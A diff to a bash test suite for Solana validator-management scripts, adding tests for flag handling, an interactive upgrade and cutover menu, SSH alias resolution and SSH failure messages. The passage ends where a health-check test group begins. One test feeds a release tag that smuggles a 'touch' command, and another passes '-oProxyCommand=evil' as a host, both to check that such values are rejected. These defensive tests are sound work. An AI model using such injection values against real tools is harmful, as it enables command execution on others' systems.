@@ -1294,6 +1294,31 @@ group "CLI validation"
   it "arise rejects an unknown flag"
   assert_contains "$(arise --nonsense)" "Unknown option"
 
+  # A value flag given last used to die on "$2: unbound variable" under set -u
+  for script in arise.sh ascend.sh reawaken.sh system.sh; do
+    case "$script" in
+      ascend.sh)   mode="upgrade" ;;
+      reawaken.sh) mode="status" ;;
+      *)           mode="" ;;
+    esac
+    it "$script names the flag that is missing its value"
+    # shellcheck disable=SC2086
+    out=$( (cd "$ROOT" && ./"$script" $mode --host) 2>&1 )
+    assert_contains "$out" "--host requires a value"
+    it "$script does not hit an unbound variable on a flag with no value"
+    assert_not_contains "$out" "unbound variable"
+
+    it "$script --help exits 0 and prints usage"
+    out=$( (cd "$ROOT" && ./"$script" --help) 2>&1 ); rc=$?
+    assert_eq "$rc" "0"
+    it "$script --help shows the usage text"
+    assert_contains "$out" "Usage:"
+    it "$script exits 1 on an unknown flag"
+    # shellcheck disable=SC2086
+    (cd "$ROOT" && ./"$script" $mode --nonsense) >/dev/null 2>&1; rc=$?
+    assert_eq "$rc" "1"
+  done
+
   # Printed commands are copy-pasted against real hosts. Without IdentitiesOnly
   # the agent offers every loaded key and can trip the server's MaxAuthTries.
   it "printed ssh commands carry the key and IdentitiesOnly"
@@ -2286,16 +2311,134 @@ group "system.sh"
   assert_eq "$(hexis_latest_tag "$(printf '%b' "$STUB_RELEASES")" firedancer-linux-amd64)" "v26.2.0+concorde.1"
 
   st_host "$WORK/st-hexis.responses" 'agave_active=active\nfd_enabled=disabled\nfd_release=\nfd_config=no\nagave_release=v4.0.0+concorde.1' "$S_HEXIS"
-  out="$(STUB_RESPONSES=$WORK/st-hexis.responses system "${st[@]}")"
+  out="$(STUB_RESPONSES=$WORK/st-hexis.responses system "${st[@]}" --print)"
 
   it "reports the client and release a Hexis Agave host runs"
   assert_contains "$out" "Runs:            Hexis Agave v4.0.0+concorde.1, sol.service active"
 
   it "offers the newer Hexis Agave release, restarting at a safe window"
-  assert_contains "$out" "upgrade     ./ascend.sh upgrade --host 1.2.3.4 --ssh-key $WORK/key --hexis-tag 'v5.0.0+concorde.1' --restart"
+  assert_contains "$out" "runs: ./ascend.sh upgrade --host 1.2.3.4 --ssh-key $WORK/key --hexis-tag 'v5.0.0+concorde.1' --restart"
 
+  it "says in plain words what each move does"
+  assert_contains "$out" "upgrade     Upgrade the Hexis Agave client, v4.0.0+concorde.1 -> v5.0.0+concorde.1. Restarts the validator at a safe window"
+  it "offers each move as system.sh with the goal, which is the way in"
+  assert_contains "$out" "./system.sh upgrade --host 1.2.3.4 --ssh-key $WORK/key"
+  it "with --print, shows under it the command that goal runs"
+  assert_order "$out" "./system.sh upgrade --host" "runs: ./ascend.sh upgrade"
+  it "without --print, the scripts behind the goals are not shown"
+  plain="$(STUB_RESPONSES=$WORK/st-hexis.responses system --host 1.2.3.4 --ssh-key "$WORK/key")"
+  assert_not_contains "$(sed -n '/From here:/,/Each one asks/p' <<<"$plain")" "ascend.sh"
+  it "and with nobody at a terminal, nothing is asked"
+  assert_not_contains "$plain" "What do you want to do?"
+
+  # At a terminal (HEXIS_ASSUME_TTY stands in for one) the report ends in a question
+  ask_sys() { HEXIS_ASSUME_TTY=1 STUB_RESPONSES="$1" system --host 1.2.3.4 --ssh-key "$WORK/key" "${@:2}"; }
+  out_q="$(ask_sys "$WORK/st-hexis.responses" <<<"q")"
+  it "at a terminal the moves are offered as numbered choices"
+  assert_contains "$out_q" "1) upgrade     Upgrade the Hexis Agave client"
+  it "choosing nothing changes nothing"
+  assert_contains "$out_q" "Nothing was changed."
+  it "and runs no script"
+  assert_not_contains "$out_q" "Running:"
+  it "just pressing Enter is choosing nothing"
+  assert_contains "$(ask_sys "$WORK/st-hexis.responses" <<<"")" "Nothing was changed."
+  it "an answer that is not one of the choices changes nothing"
+  assert_contains "$(ask_sys "$WORK/st-hexis.responses" <<<"9")" "Nothing was changed."
+  out_1="$(ask_sys "$WORK/st-hexis.responses" -- --dry-run <<<"1")"
+  it "a number runs that move through the script that owns it"
+  assert_contains "$out_1" "Running: ./ascend.sh upgrade --host 1.2.3.4 --ssh-key $WORK/key --hexis-tag 'v5.0.0+concorde.1' --restart --dry-run"
+  it "the goal's name is taken as well as its number"
+  assert_contains "$(ask_sys "$WORK/st-hexis.responses" -- --dry-run <<<"firedancer")" "Running: ./reawaken.sh stage"
+  it "--print never asks"
+  assert_not_contains "$(ask_sys "$WORK/st-hexis.responses" --print <<<"1")" "What do you want to do?"
+  it "a goal that does not apply is not offered"
+  assert_not_contains "$out" "./system.sh agave"
+  it "a unit name that is not the default is carried in the offered command"
+  assert_contains "$(STUB_RESPONSES=$WORK/st-hexis.responses system "${st[@]}" --agave-service validator)" \
+    "./system.sh upgrade --host 1.2.3.4 --ssh-key $WORK/key --agave-service validator"
+
+  # What system.sh does after the script it handed over to returns. The scripts
+  # behind the goals are stood in for by ones that say what they were given and
+  # end with the status asked of them, in a copy of the checkout.
+  fk="$WORK/fake-checkout"; mkdir -p "$fk"
+  cp "$ROOT/system.sh" "$fk/"; cp -R "$ROOT/lib" "$fk/"
+  for s in reawaken.sh ascend.sh; do
+    printf '#!/usr/bin/env bash\necho "FAKE %s $*"\n[[ "$1" == "${FAKE_FAIL_MODE:-}" ]] && exit "${FAKE_RC:-1}"\nexit 0\n' "$s" > "$fk/$s"
+    chmod +x "$fk/$s"
+  done
+  st_host "$WORK/st-jito.responses" 'agave_active=active\nfd_enabled=disabled\nfd_release=\nfd_config=no' "$S_JITO"
+  fsys() { ( cd "$fk" && STUB_RESPONSES="$1" ./system.sh "${@:2}" ) 2>&1; }
+
+  out="$(fsys "$WORK/st-jito.responses" firedancer "${st[@]}")"; rc=$?
+  it "after staging, system.sh says the cutover is the next step"
+  assert_contains "$out" "The next step is the cutover: it stops Jito and starts Firedancer."
+  it "and with nobody to ask, gives the command for it and stops there"
+  assert_contains "$out" "When you are ready:  ./system.sh firedancer --host 1.2.3.4"
+  assert_not_contains "$out" "FAKE reawaken.sh cutover"
+  it "a step that worked ends with status 0"
+  assert_eq "$rc" "0"
+
+  out="$(HEXIS_ASSUME_TTY=1 fsys "$WORK/st-jito.responses" firedancer "${st[@]}" <<<"y")"
+  it "at a terminal, saying yes carries on into the cutover"
+  assert_order "$out" "FAKE reawaken.sh stage" "FAKE reawaken.sh cutover --host 1.2.3.4 --ssh-key $WORK/key"
+  it "and ends by pointing back at the report"
+  assert_contains "$out" "Done. See how the host is doing:  ./system.sh --host 1.2.3.4"
+
+  out="$(HEXIS_ASSUME_TTY=1 fsys "$WORK/st-jito.responses" firedancer "${st[@]}" <<<"")"
+  it "anything but yes leaves the host staged and does not cut over"
+  assert_not_contains "$out" "FAKE reawaken.sh cutover"
+  assert_contains "$out" "When you are ready:"
+
+  out="$(HEXIS_ASSUME_TTY=1 fsys "$WORK/st-jito.responses" firedancer "${st[@]}" -- --dry-run <<<"y")"
+  it "a dry run of the stage is not followed by an offer to cut over"
+  assert_not_contains "$out" "Cut over now"
+  assert_not_contains "$out" "FAKE reawaken.sh cutover"
+
+  out="$(FAKE_FAIL_MODE=stage FAKE_RC=3 HEXIS_ASSUME_TTY=1 fsys "$WORK/st-jito.responses" firedancer "${st[@]}" <<<"y")"; rc=$?
+  it "a step that failed is said to have failed, with its status"
+  assert_contains "$out" "'firedancer' did not finish (exit 3). Nothing further was done from here."
+  it "and system.sh ends with that status"
+  assert_eq "$rc" "3"
+  it "and the next step is not offered or run"
+  assert_not_contains "$out" "cutover"
+
+  out="$(FAKE_FAIL_MODE=cutover FAKE_RC=4 HEXIS_ASSUME_TTY=1 fsys "$WORK/st-jito.responses" firedancer "${st[@]}" <<<"y")"; rc=$?
+  it "a cutover that failed after a good stage is reported with its status"
+  assert_contains "$out" "The cutover did not finish (exit 4)."
+  assert_eq "$rc" "4"
+
+  # The Hexis signer, asked for when the move needs it and it was not given
+  out="$(HEXIS_ASSUME_TTY=1 fsys "$WORK/st-jito.responses" hexis "${st[@]}" <<<"$WORK/nope.json
+$WORK/signer.json")"
+  it "the hexis goal asks for the signer keypair at a terminal"
+  assert_contains "$out" "signing_key.json Hexis gave you"
+  it "a path that is not a file is asked for again"
+  assert_contains "$out" "No such file: $WORK/nope.json"
+  it "and the file given is passed to the script that needs it"
+  assert_contains "$out" "FAKE ascend.sh migrate --host 1.2.3.4 --ssh-key $WORK/key --hexis-tag v5.0.0+concorde.1 --restart --hexis-signer $WORK/signer.json"
+
+  out="$(HEXIS_ASSUME_TTY=1 fsys "$WORK/st-jito.responses" hexis "${st[@]}" <<<"")"
+  it "Enter leaves the signer to be made on the host"
+  assert_not_contains "$(grep FAKE <<<"$out")" "--hexis-signer"
+
+  out="$(HEXIS_ASSUME_TTY=1 fsys "$WORK/st-jito.responses" hexis "${st[@]}" -- --hexis-signer "$WORK/signer.json" </dev/null)"
+  it "a signer given after -- is not asked for again"
+  assert_not_contains "$out" "Path to it on this machine"
+
+  out="$(fsys "$WORK/st-jito.responses" hexis "${st[@]}" </dev/null)"
+  it "with nobody to ask, the signer is not asked for"
+  assert_not_contains "$out" "Path to it on this machine"
+
+  out="$(HEXIS_ASSUME_TTY=1 fsys "$WORK/st-jito.responses" "${st[@]}" <<<"hexis
+$WORK/signer.json")"
+  it "a move chosen from the menu is asked what it needs and then run"
+  assert_contains "$out" "FAKE ascend.sh migrate --host 1.2.3.4 --ssh-key $WORK/key --hexis-tag v5.0.0+concorde.1 --restart --hexis-signer $WORK/signer.json"
+  it "a move that is one step ends by pointing back at the report"
+  assert_contains "$out" "Done. See how the host is doing:"
+
+  out="$(STUB_RESPONSES=$WORK/st-hexis.responses system "${st[@]}" --print)"
   it "offers staging Firedancer with the newest Firedancer release, not the Agave one"
-  assert_contains "$out" "firedancer  ./reawaken.sh stage --host 1.2.3.4 --ssh-key $WORK/key --fd-tag 'v26.2.0+concorde.1'"
+  assert_contains "$out" "runs: ./reawaken.sh stage --host 1.2.3.4 --ssh-key $WORK/key --fd-tag 'v26.2.0+concorde.1'"
 
   it "does not offer going back to Agave on a host that is on Agave"
   assert_not_contains "$out" "rollback"
@@ -2312,16 +2455,16 @@ group "system.sh"
   assert_contains "$(STUB_RESPONSES=$WORK/st-hexis.responses system firedancer "${st[@]}" -- --dry-run --concorde-tables "$T")" "Mode: stage  Host: sol@1.2.3.4"
 
   st_host "$WORK/st-staged.responses" 'agave_active=active\nfd_enabled=disabled\nfd_release=v26.2.0+concorde.1\nfd_config=yes\nagave_release=v5.0.0+concorde.1' "$S_HEXIS"
-  out="$(STUB_RESPONSES=$WORK/st-staged.responses system "${st[@]}")"
+  out="$(STUB_RESPONSES=$WORK/st-staged.responses system "${st[@]}" --print)"
 
   it "once Firedancer is staged, the firedancer goal becomes the cutover"
-  assert_contains "$out" "firedancer  ./reawaken.sh cutover --host 1.2.3.4 --ssh-key $WORK/key"
+  assert_contains "$out" "runs: ./reawaken.sh cutover --host 1.2.3.4 --ssh-key $WORK/key"
 
   st_host "$WORK/st-fd-jag.responses" "agave_active=inactive\nfd_active=active\nfd_enabled=enabled\nfd_release=v26.1.0+concorde.1\nfd_config=yes\njag_snap=up" "$S_JITO$S_HEXIS"
   # --- the four clients a host can be running ---------------------------------
   S_TESTNET="    --expected-genesis-hash 4uhcVJyU9pJkvQyS88uRDiswHXSCkY3zQawwpjk2NsNY ${SL}"
   st_host "$WORK/st-testnet.responses" "agave_active=active\nfd_active=inactive\nfd_enabled=disabled" "$S_TESTNET"
-  kinds_out="$(STUB_RESPONSES=$WORK/st-testnet.responses system "${st[@]}")"
+  kinds_out="$(STUB_RESPONSES=$WORK/st-testnet.responses system "${st[@]}" --print)"
   it "a plain Agave validator on testnet is reported, with no Hexis move offered"
   assert_contains "$kinds_out" "Runs:            plain Agave"
   assert_contains "$kinds_out" "From here:       nothing — the Hexis builds are mainnet only"
@@ -2336,7 +2479,7 @@ group "system.sh"
     printf '%s\n' '*other-firedancer-kind*|jito'
     printf '%s\n' '*other-firedancer*|/etc/firedancer/config.toml'
   } > "$WORK/st-other-fd.responses"
-  kinds_out="$(STUB_RESPONSES=$WORK/st-other-fd.responses system "${st[@]}")"
+  kinds_out="$(STUB_RESPONSES=$WORK/st-other-fd.responses system "${st[@]}" --print)"
   it "a Firedancer taking Jito bundles that these scripts did not install is named as that"
   assert_contains "$kinds_out" "Runs:            Firedancer taking Jito bundles, config /etc/firedancer/config.toml"
 
@@ -2368,13 +2511,13 @@ group "system.sh"
   NO_MONARCH='*monarch@1.2.3.4 true|@fail'
 
   adm_host "$WORK/adm-ok.responses" "" ""
-  out="$(STUB_RESPONSES=$WORK/adm-ok.responses system "${st[@]}")"
+  out="$(STUB_RESPONSES=$WORK/adm-ok.responses system "${st[@]}" --print)"
   it "a host whose default admin user takes the key is left as it is"
   assert_not_contains "$out" "Admin user:"
   assert_not_contains "$out" "--admin-user"
 
   adm_host "$WORK/adm-ubuntu.responses" "" "$NO_MONARCH\n*admin-candidates*|ubuntu\\\\nops\n*ubuntu@1.2.3.4*admin-sudo*|nopass"
-  out="$(STUB_RESPONSES=$WORK/adm-ubuntu.responses system "${st[@]}")"
+  out="$(STUB_RESPONSES=$WORK/adm-ubuntu.responses system "${st[@]}" --print)"
   it "a host without the default admin user gets the one that does hold sudo"
   assert_contains "$out" "Admin user:      ubuntu, with passwordless sudo — there is no 'monarch' login for this key"
 
@@ -2386,12 +2529,12 @@ group "system.sh"
   assert_contains "$(STUB_RESPONSES=$WORK/adm-ubuntu.responses system firedancer "${st[@]}" --print)" "--admin-user ubuntu"
 
   adm_host "$WORK/adm-second.responses" "" "$NO_MONARCH\n*admin-candidates*|deploy\\\\nops\n*deploy@1.2.3.4*admin-sudo*|\n*ops@1.2.3.4*admin-sudo*|pass"
-  out="$(STUB_RESPONSES=$WORK/adm-second.responses system "${st[@]}")"
+  out="$(STUB_RESPONSES=$WORK/adm-second.responses system "${st[@]}" --print)"
   it "a login that holds no sudo is passed over for one that does"
   assert_contains "$out" "Admin user:      ops, with sudo by password"
 
   adm_host "$WORK/adm-none.responses" "" "$NO_MONARCH\n*admin-candidates*|deploy\n*deploy@1.2.3.4*admin-sudo*|"
-  out="$(STUB_RESPONSES=$WORK/adm-none.responses system "${st[@]}")"
+  out="$(STUB_RESPONSES=$WORK/adm-none.responses system "${st[@]}" --print)"
   it "a host with no admin login at all is said to have none"
   assert_contains "$out" "Admin user:      none found"
   assert_contains "$out" "--root-user"
@@ -2404,10 +2547,10 @@ group "system.sh"
 
   adm_host "$WORK/chk-clean.responses" "chk_root_owner=root\nchk_groups=sol users\nchk_sudo=no\nchk_ufw=active\nchk_keys=" ""
   it "a clean host is said to be clean, with what was looked at"
-  assert_contains "$(STUB_RESPONSES=$WORK/chk-clean.responses system "${st[@]}")" "Host checks:     nothing found (owner of /, sol's privileges, firewall, key file modes)"
+  assert_contains "$(STUB_RESPONSES=$WORK/chk-clean.responses system "${st[@]}" --print)" "Host checks:     nothing found (owner of /, sol's privileges, firewall, key file modes)"
 
   adm_host "$WORK/chk-bad.responses" "chk_root_owner=sol\nchk_groups=sol users docker\nchk_sudo=nopass\nchk_ufw=inactive\nchk_keys=/home/sol/staked_identity.json " ""
-  out="$(STUB_RESPONSES=$WORK/chk-bad.responses system "${st[@]}")"
+  out="$(STUB_RESPONSES=$WORK/chk-bad.responses system "${st[@]}" --print)"
   it "a root directory that is not root's is reported with its fix"
   assert_contains "$out" "/ is owned by sol, not root"
   assert_contains "$out" "monarch@1.2.3.4 'sudo chown root:root /'"
@@ -2430,7 +2573,7 @@ group "system.sh"
 
   adm_host "$WORK/chk-unknown.responses" "" ""
   it "a host the checks could not read is not called clean"
-  assert_not_contains "$(STUB_RESPONSES=$WORK/chk-unknown.responses system "${st[@]}")" "Host checks:"
+  assert_not_contains "$(STUB_RESPONSES=$WORK/chk-unknown.responses system "${st[@]}" --print)" "Host checks:"
 
   it "says there is nothing to upgrade on the newest release"
   assert_contains "$out" "upgrade     nothing to do: already on v5.0.0+concorde.1"
@@ -2441,26 +2584,26 @@ group "system.sh"
   assert_contains "$out" "rc=0"
 
   st_host "$WORK/st-fd.responses" 'agave_active=inactive\nfd_active=active\nfd_enabled=enabled\nfd_release=v26.1.0+concorde.1\nfd_config=yes\nagave_release=v5.0.0+concorde.1' "$S_HEXIS"
-  out="$(STUB_RESPONSES=$WORK/st-fd.responses system "${st[@]}")"
+  out="$(STUB_RESPONSES=$WORK/st-fd.responses system "${st[@]}" --print)"
 
   it "reports a host that runs Firedancer, and the Agave client kept behind it"
   assert_contains "$out" "Runs:            Firedancer with the Hexis Concorde"
   assert_contains "$out" "Firedancer:      v26.1.0+concorde.1, firedancer.service active"
 
   it "upgrade on a Firedancer host is the Firedancer upgrade"
-  assert_contains "$out" "upgrade     ./reawaken.sh upgrade --host 1.2.3.4 --ssh-key $WORK/key --fd-tag 'v26.2.0+concorde.1'"
+  assert_contains "$out" "runs: ./reawaken.sh upgrade --host 1.2.3.4 --ssh-key $WORK/key --fd-tag 'v26.2.0+concorde.1'"
 
   it "and the way back to Agave is offered"
-  assert_contains "$out" "agave       ./reawaken.sh rollback --host 1.2.3.4 --ssh-key $WORK/key"
+  assert_contains "$out" "runs: ./reawaken.sh rollback --host 1.2.3.4 --ssh-key $WORK/key"
 
   it "never offers the Agave upgrade while Firedancer is the running client"
   assert_not_contains "$out" "ascend.sh"
 
   st_host "$WORK/st-jito.responses" 'agave_active=active\nfd_enabled=disabled\nfd_release=\nfd_config=no\nagave_release=' "$S_JITO"
-  out="$(STUB_RESPONSES=$WORK/st-jito.responses system "${st[@]}")"
+  out="$(STUB_RESPONSES=$WORK/st-jito.responses system "${st[@]}" --print)"
 
   it "a Jito host is offered the move to the Hexis Agave client"
-  assert_contains "$out" "hexis       ./ascend.sh migrate --host 1.2.3.4 --ssh-key $WORK/key --hexis-tag 'v5.0.0+concorde.1' --restart"
+  assert_contains "$out" "runs: ./ascend.sh migrate --host 1.2.3.4 --ssh-key $WORK/key --hexis-tag 'v5.0.0+concorde.1' --restart"
 
   it "and is told how to switch between Jito and Agave or change version"
   assert_contains "$out" "./arise.sh --host 1.2.3.4 --ssh-key $WORK/key --identity <staked_identity.json> --vote-account <pubkey> --network <net> --client <jito|agave> --client-version <tag> --restart"
@@ -2476,7 +2619,7 @@ group "system.sh"
 
   printf '%s\n' '*echo ok*|ok' > "$WORK/st-fresh.responses"
   it "a host with no validator is pointed at arise.sh, which is not run from here"
-  out="$(STUB_RESPONSES=$WORK/st-fresh.responses system "${st[@]}")"
+  out="$(STUB_RESPONSES=$WORK/st-fresh.responses system "${st[@]}" --print)"
   assert_contains "$out" "no validator is set up"
   assert_contains "$out" "./arise.sh --host 1.2.3.4"
 
@@ -2487,7 +2630,7 @@ group "system.sh"
   assert_contains "$out" "rc=1"
 
   st_host "$WORK/st-upfd.responses" 'agave_active=inactive\nfd_active=active\nfd_enabled=enabled\nfd_release=v26.11.0\nfd_config=yes\nfd_arb=no' "$S_JITO"
-  out="$(STUB_RESPONSES=$WORK/st-upfd.responses system "${st[@]}")"
+  out="$(STUB_RESPONSES=$WORK/st-upfd.responses system "${st[@]}" --print)"
 
   it "an vanilla Firedancer these scripts staged is reported as that"
   assert_contains "$out" "Runs:            vanilla Firedancer"
@@ -2504,7 +2647,7 @@ group "system.sh"
   assert_not_contains "$out" "Mode:"
 
   it "going back to Agave is still offered there"
-  assert_contains "$(STUB_RESPONSES=$WORK/st-upfd.responses system "${st[@]}")" "agave       ./reawaken.sh rollback --host 1.2.3.4"
+  assert_contains "$(STUB_RESPONSES=$WORK/st-upfd.responses system "${st[@]}" --print)" "runs: ./reawaken.sh rollback --host 1.2.3.4"
 
   it "a release whose tag carries shell syntax is not put into a command"
   out="$(STUB_RELEASES="v9';touch $WORK/pwned;'|agave-validator-linux-amd64" STUB_RESPONSES=$WORK/st-hexis.responses system upgrade "${st[@]}" -- --dry-run; echo "rc=$?")"
@@ -2837,6 +2980,510 @@ group "client switch (arise.sh on a live host)"
 
   it "a dry run says what --restart would do"
   assert_contains "$(arise "${sw_base[@]}" --dry-run --restart)" "[DRY RUN] --restart: if a validator is running, would wait for a restart window"
+fi
+
+if should_run "alias"; then
+group "SSH config aliases and why a connection failed"
+  # shellcheck source=../lib/hexis.sh
+  source "${ROOT}/lib/hexis.sh"
+  # shellcheck source=../lib/remote.sh
+  source "${ROOT}/lib/remote.sh"
+
+  mkdir -p "$WORK/home/.ssh"
+  cp "$WORK/key" "$WORK/home/.ssh/alias_key"
+  {
+    echo "chimp_main|5.6.7.8|~/.ssh/alias_key|22|"
+    echo "nokey|5.6.7.9||22|"
+    echo "jumped|5.6.7.10|$WORK/key|22|bastion"
+    echo "oddport|5.6.7.11|$WORK/key|2222|"
+    echo "missingkey|5.6.7.12|~/.ssh/not-there|22|"
+  } > "$WORK/sshconfig"
+  al() { ( export HOME="$WORK/home" STUB_SSH_CONFIG="$WORK/sshconfig"; SSH_HOST="$1"; SSH_KEY="${2-}"
+           resolve_host_alias >/dev/null; echo "$SSH_HOST|$SSH_KEY|$HOST_ALIAS|$KEY_FROM_CONFIG" ); }
+
+  it "an alias becomes its address, with the key its config names"
+  assert_eq "$(al chimp_main)" "5.6.7.8|$WORK/home/.ssh/alias_key|chimp_main|true"
+  it "a key given on the command line wins over the config's"
+  assert_eq "$(al chimp_main /my/key)" "5.6.7.8|/my/key|chimp_main|false"
+  it "an alias with no key of its own leaves the key to be asked for"
+  assert_eq "$(al nokey)" "5.6.7.9||nokey|false"
+  it "a key the config names but that does not exist is not used"
+  assert_eq "$(al missingkey)" "5.6.7.12||missingkey|false"
+  it "an alias with a proxy is connected to through the alias, so ssh keeps the proxy"
+  assert_eq "$(al jumped)" "jumped|$WORK/key|jumped|true"
+  it "and so is one with its own port"
+  assert_eq "$(al oddport)" "oddport|$WORK/key|oddport|true"
+  it "an IP address is left alone"
+  assert_eq "$(al 1.2.3.4 /k)" "1.2.3.4|/k||false"
+  it "a name the config does not know is left alone"
+  assert_eq "$(al validator.example.com /k)" "validator.example.com|/k||false"
+  it "something that is not a name is never looked up"
+  assert_eq "$(al '-oProxyCommand=evil' /k)" "-oProxyCommand=evil|/k||false"
+  it "a user@ in front of an alias is dropped before it is looked up"
+  assert_eq "$(al sol@chimp_main)" "5.6.7.8|$WORK/home/.ssh/alias_key|chimp_main|true"
+
+  al_host() {
+    printf '%s\n' '*echo ok*|ok' '*system-facts*|agave_active=active\nfd_enabled=disabled\nfd_release=\nfd_config=no' \
+      '*cat /home/sol/validator.sh*|#!/bin/bash\nexec agave-validator \\\\\\\\\n    --identity /home/sol/identity.json \\\\\\\\\n    --block-engine-url https://ny.mainnet.block-engine.jito.wtf \\\\\\\\\n    --expected-genesis-hash 5eykt4UsFv8P8NJdTREpY1vzqKqZKvdpKuc147dw2N9d \\\\\\\\\n    --ledger /mnt/ledger'
+  }
+  al_host > "$WORK/alias-host.responses"
+  export STUB_RELEASES='v26.2.0+concorde.1|firedancer-linux-amd64\nv5.0.0+concorde.1|agave-validator-linux-amd64,checksums.txt'
+  out=$(HOME="$WORK/home" STUB_SSH_CONFIG="$WORK/sshconfig" STUB_RESPONSES="$WORK/alias-host.responses" \
+        STUB_LOG="$WORK/alias.log" system --host chimp_main)
+  it "system.sh takes the address and key from the alias, with no --ssh-key"
+  assert_contains "$out" "Host:            sol@5.6.7.8"
+  it "it connects to the address with the config's key"
+  assert_contains "$(cat "$WORK/alias.log")" "-i $WORK/home/.ssh/alias_key sol@5.6.7.8"
+  it "each move is offered as this script with the goal, by alias"
+  assert_contains "$out" "./system.sh firedancer --host chimp_main"
+  it "and carries no key path"
+  assert_not_contains "$(grep -F 'system.sh firedancer' <<<"$out")" "--ssh-key"
+  it "the command that goal hands over to uses the alias too"
+  assert_contains "$(HOME="$WORK/home" STUB_SSH_CONFIG="$WORK/sshconfig" STUB_RESPONSES="$WORK/alias-host.responses" \
+    system firedancer --host chimp_main --print)" "Would run: ./reawaken.sh stage --host chimp_main --fd-tag"
+
+  out=$(HOME="$WORK/home" STUB_SSH_CONFIG="$WORK/sshconfig" STUB_RESPONSES="$WORK/alias-host.responses" \
+        system --host chimp_main --ssh-key "$WORK/key")
+  it "a key given beside the alias is carried in the printed commands"
+  assert_contains "$out" "--host chimp_main --ssh-key $WORK/key"
+
+  out=$(HOME="$WORK/home" STUB_SSH_CONFIG="$WORK/sshconfig" system --host nokey)
+  it "an alias with no key says how to give one"
+  assert_contains "$out" "--ssh-key is required (or --host <an alias in your SSH config that has an IdentityFile>)"
+
+  for script in ascend reawaken; do
+    mode=upgrade; extra=(--hexis-binary "$WORK/binary")
+    if [[ "$script" == reawaken ]]; then mode=status; extra=(); fi
+    it "$script.sh takes an alias too"
+    out=$( (cd "$ROOT" && HOME="$WORK/home" STUB_SSH_CONFIG="$WORK/sshconfig" STUB_EXIT=1 \
+      ./"$script".sh "$mode" --host chimp_main ${extra[@]+"${extra[@]}"}) 2>&1 )
+    assert_contains "$out" "Host: sol@5.6.7.8"
+  done
+  it "arise.sh takes an alias too"
+  out=$(HOME="$WORK/home" STUB_SSH_CONFIG="$WORK/sshconfig" arise --host chimp_main --identity "$WORK/id.json" \
+    --vote-account 7Np41oeYqPefeNQEHSv1UDhYrehxin3NStELsSKCT4K2 --network testnet --client-version v4.4.1-jito --dry-run)
+  assert_contains "$out" "sol@5.6.7.8"
+  it "arise.sh does not record how the host was reached"
+  assert_not_contains "$(sed -n '/\.arise-flags (mode 600)/,/^$/p' <<<"$out")" "chimp_main"
+
+  # Why a connection failed
+  SSH_KEY="$WORK/key"
+  ex() { ssh_explain_failure "$1" "sol@1.2.3.4"; }
+  it "a timeout is told apart"
+  assert_contains "$(ex 'ssh: connect to host 1.2.3.4 port 22: Operation timed out')" "no answer from 1.2.3.4 within 10 seconds"
+  it "Linux's wording of a timeout is the same case"
+  assert_contains "$(ex 'ssh: connect to host 1.2.3.4 port 22: Connection timed out')" "no answer from 1.2.3.4"
+  it "a refused connection is told apart"
+  assert_contains "$(ex 'ssh: connect to host 1.2.3.4 port 22: Connection refused')" "nothing accepts SSH on port 22"
+  it "a refused key names the user and what to check"
+  assert_contains "$(ex 'sol@1.2.3.4: Permission denied (publickey).')" "refused this key for 'sol': that user does not exist there, or the key is not in its authorized_keys"
+  it "a key with no passphrase is not blamed on the agent"
+  assert_not_contains "$(ex 'sol@1.2.3.4: Permission denied (publickey).')" "passphrase"
+  ssh-keygen -q -t ed25519 -N 'a passphrase' -f "$WORK/lockedkey" <<<y >/dev/null 2>&1
+  it "a key with a passphrase that no agent holds is pointed out"
+  assert_contains "$(SSH_KEY="$WORK/lockedkey" SSH_AUTH_SOCK="$WORK/no-agent" ex 'sol@1.2.3.4: Permission denied (publickey).')" \
+    "has a passphrase and is not loaded in your ssh-agent"
+  it "a changed host key says not to connect unless the server was reinstalled"
+  out=$(ex '@@@ WARNING: REMOTE HOST IDENTIFICATION HAS CHANGED! @@@
+Host key verification failed.')
+  assert_contains "$out" "ssh-keygen -R 1.2.3.4"
+  assert_contains "$out" "do not connect"
+  it "a name that does not resolve is told apart"
+  assert_contains "$(ex 'ssh: Could not resolve hostname nope: nodename nor servname provided')" "does not resolve"
+  it "a connection closed before login suggests a ban"
+  assert_contains "$(ex 'kex_exchange_identification: Connection closed by remote host')" "fail2ban may have banned this address"
+  it "an error it does not know is quoted, without control characters"
+  assert_eq "$(ex "$(printf 'first line\nsomething \033[31mnew\033[0m happened')")" "ssh said: something [31mnew[0m happened"
+  it "no error text at all is said plainly"
+  assert_eq "$(ex '')" "ssh gave no reason"
+
+  out=$(STUB_SSH_FAIL='ssh: connect to host 1.2.3.4 port 22: Connection refused' system --host 1.2.3.4 --ssh-key "$WORK/key")
+  it "system.sh says why a host cannot be reached"
+  assert_contains "$out" "Why: 1.2.3.4 answers, but nothing accepts SSH on port 22"
+  it "and still points a new server at arise.sh"
+  assert_contains "$out" "./arise.sh --host 1.2.3.4"
+
+  for script in ascend reawaken; do
+    mode=upgrade; extra=(--hexis-binary "$WORK/binary")
+    if [[ "$script" == reawaken ]]; then mode=status; extra=(); fi
+    it "$script.sh says why a host cannot be reached"
+    out=$( (cd "$ROOT" && STUB_SSH_FAIL='sol@1.2.3.4: Permission denied (publickey).' \
+      ./"$script".sh "$mode" --host 1.2.3.4 --ssh-key "$WORK/key" ${extra[@]+"${extra[@]}"}) 2>&1 )
+    assert_contains "$out" "Why: 1.2.3.4 refused this key for 'sol'"
+  done
+
+  it "arise.sh says why the admin login failed"
+  out=$(STUB_SSH_FAIL='ssh: connect to host 1.2.3.4 port 22: Operation timed out' arise --host 1.2.3.4 --ssh-key "$WORK/key" \
+    --identity "$WORK/id.json" --vote-account 7Np41oeYqPefeNQEHSv1UDhYrehxin3NStELsSKCT4K2 --network testnet --client-version v4.4.1-jito)
+  assert_contains "$out" "Why: no answer from 1.2.3.4 within 10 seconds"
+  it "arise.sh says why the --root-user login failed"
+  out=$(STUB_SSH_FAIL='root@1.2.3.4: Permission denied (publickey).' arise --host 1.2.3.4 --ssh-key "$WORK/key" --root-user root \
+    --identity "$WORK/id.json" --vote-account 7Np41oeYqPefeNQEHSv1UDhYrehxin3NStELsSKCT4K2 --network testnet --client-version v4.4.1-jito)
+  assert_contains "$out" "Why: 1.2.3.4 refused this key for 'root'"
+fi
+
+if should_run "health"; then
+group "validator health in system.sh"
+  # shellcheck source=../lib/hexis.sh
+  source "${ROOT}/lib/hexis.sh"
+  # shellcheck source=../lib/firedancer.sh
+  source "${ROOT}/lib/firedancer.sh"
+
+  # Run the generated host lines here. curl is a stub that answers each RPC
+  # method with the file of that name, and nothing when there is none.
+  hc="$(mktemp -d)"; mkdir "$hc/bin" "$hc/rpc"
